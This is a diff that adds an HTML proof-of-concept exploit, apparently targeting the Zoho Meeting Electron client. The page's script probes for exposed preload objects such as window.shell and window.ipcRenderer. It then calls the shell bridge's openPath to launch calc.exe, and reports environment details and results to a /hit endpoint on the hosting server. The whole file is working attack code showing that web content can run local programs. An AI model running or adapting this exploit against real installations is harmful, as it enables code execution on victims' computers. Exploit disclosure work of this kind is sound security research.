@@ -1,0 +1,9 @@
+<!doctype html><meta charset="utf-8"><title>Zoho Meeting openPath Calc PoC</title><pre id="log"></pre><script>const logEl = document.getElementById("log");
+function log(value) { const text = typeof value === "string" ? value : JSON.stringify(value, null, 2); logEl.textContent += text + "\n";}
+(async () => { const data = { href: location.href, userAgent: navigator.userAgent, hasShell: !!window.shell, hasShellApi: !!(window.shell && window.shell.API), hasIpcRenderer: !!window.ipcRenderer, hasIpcApi: !!(window.ipcRenderer && window.ipcRenderer.API), hasElectronObject: !!window.electronObject };
+log(data);
+try { await fetch("/hit?stage=preload&d=" + encodeURIComponent(JSON.stringify(data))); } catch (_) {}
+try { const sh = window.shell.API(); log({ shellKeys: Object.keys(sh).slice(0, 40) });
+const result = await sh.openPath("C:\\Windows\\System32\\calc.exe"); log({ openPathResult: result });
+try { await fetch("/hit?stage=openPath&d=" + encodeURIComponent(JSON.stringify({ result }))); } catch (_) {} } catch (e) { log("openPath error: " + String(e));
+try { await fetch("/hit?stage=error&d=" + encodeURIComponent(String(e))); } catch (_) {} }})();</script>
